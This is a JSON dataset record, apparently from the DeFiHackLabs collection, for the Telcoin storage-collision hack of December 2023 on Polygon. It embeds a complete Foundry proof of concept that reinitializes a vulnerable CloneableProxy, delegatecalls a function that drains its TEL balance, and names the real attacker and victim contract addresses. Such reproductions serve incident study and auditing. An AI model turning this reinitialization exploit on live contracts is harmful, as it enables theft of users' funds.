@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20231225_telcoin",
+  "slug": "telcoin_storagecollisio",
+  "vuln_type": "Storage Collision",
+  "protocol_name": "Telcoin",
+  "attack_date": "2023-12-25",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Telcoin - Storage Collision - Lost: ~1,24M - Lost: ~1,24M",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~1,24M\n// Attacker : https://polygonscan.com/address/0xdb4b84f0e601e40a02b54497f26e03ef33f3a5b7\n// Vulnerable Contract : https://polygonscan.com/address/0x56bcadff30680ebb540a84d75c182a5dc61981c0\n// Attack Tx (CloneableProxy#1) : https://app.blocksec.com/explorer/tx/polygon/0x35f50851c3b754b4565dc3e69af8f9bdb6555edecc84cf0badf8c1e8141d902d\n\n// @Analysis\n// https://blocksec.com/phalcon/blog/telcoin-security-incident-in-depth-analysis\n// https://hacked.slowmist.io/?c=&page=2\n\ninterface ICloneableProxy {\n    function initialize(address _logic, bytes memory data) external;\n}\n\ncontract ContractTest is Test {\n    // CloneableProxy#1 created and 'initialized' at tx:\n    // https://app.blocksec.com/explorer/tx/polygon/0x1a31cb6f417d30fe8769328b3412bfb0d70247a82009ef28dfab5730c82acd05\n    ICloneableProxy private constant CloneableProxy = ICloneableProxy(0x56BCADff30680EBB540a84D75c182A5dC61981C0);\n    IERC20 private constant TEL = IERC20(0xdF7837DE1F2Fa4631D716CF2502f8b230F1dcc32);\n\n    function setUp() public {\n        vm.createSelectFork(\"polygon\", 51_546_495);\n        vm.label(address(CloneableProxy), \"CloneableProxy#1\");\n        vm.label(address(TEL), \"TEL\");\n    }\n\n    function testExploit() public {\n        emit log_named_decimal_uint(\"Attacker TEL balance before exploit\", TEL.balanceOf(address(this)), TEL.decimals());\n        bytes32 cloneableProxyPackedSlot0 = vm.load(address(CloneableProxy), bytes32(uint256(0)));\n        console.log(\"----------------------------------------------------------------\");\n        emit log_named_bytes32(\n            \"CloneableProxy#1 storage packed slot 0 contents before exploit and reinitialization\",\n            cloneableProxyPackedSlot0\n        );\n        console.log(\"----------------------------------------------------------------\");\n        console.log(\n            \"CloneableProxy#1 storage packed slot 0 contents before exploit and reinitialization (two least significant bytes): uint8 _initializing: %s, bool _initialized: %s\",\n            uint8(cloneableProxyPackedSlot0[30]),\n            uint8(cloneableProxyPackedSlot0[31])\n        );\n        console.log(\"----------------------------------------------------------------\");\n        console.log(\"---Exploit Time---\");\n\n        bytes memory data = abi.encodePacked(this.transferTELFromCloneableProxy.selector);\n        CloneableProxy.initialize(address(this), data);\n\n        cloneableProxyPackedSlot0 = vm.load(address(CloneableProxy), bytes32(uint256(0)));\n        console.log(\"----------------------------------------------------------------\");\n        emit log_named_bytes32(\n            \"CloneableProxy#1 storage packed slot 0 contents after exploit and reinitialization\",\n            cloneableProxyPackedSlot0\n        );\n        console.log(\"----------------------------------------------------------------\");\n        console.log(\n            \"CloneableProxy#1 storage packed slot 0 contents after exploit and reinitialization (two least significant bytes): uint8 _initializing: %s, bool _initialized: %s\",\n            uint8(cloneableProxyPackedSlot0[30]),\n            uint8(cloneableProxyPackedSlot0[31])\n        );\n        console.log(\"----------------------------------------------------------------\");\n        emit log_named_decimal_uint(\"Attacker TEL balance after exploit\", TEL.balanceOf(address(this)), TEL.decimals());\n\n        // Sanity test after exploit\n        vm.expectRevert(\"Initializable: contract is already initialized\");\n        CloneableProxy.initialize(address(this), \"\");\n    }\n\n    function implementation() external view returns (address) {\n        return address(this);\n    }\n\n    // Function will be delegatecalled from CloneableProxy#1\n    // Transfer only TEL because victim proxy doesn't have LINK balance\n    function transferTELFromCloneableProxy() external {\n        TEL.transfer(msg.sender, TEL.balanceOf(address(CloneableProxy)));\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2023-12/Telcoin_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~1,24M"
+  }
+}
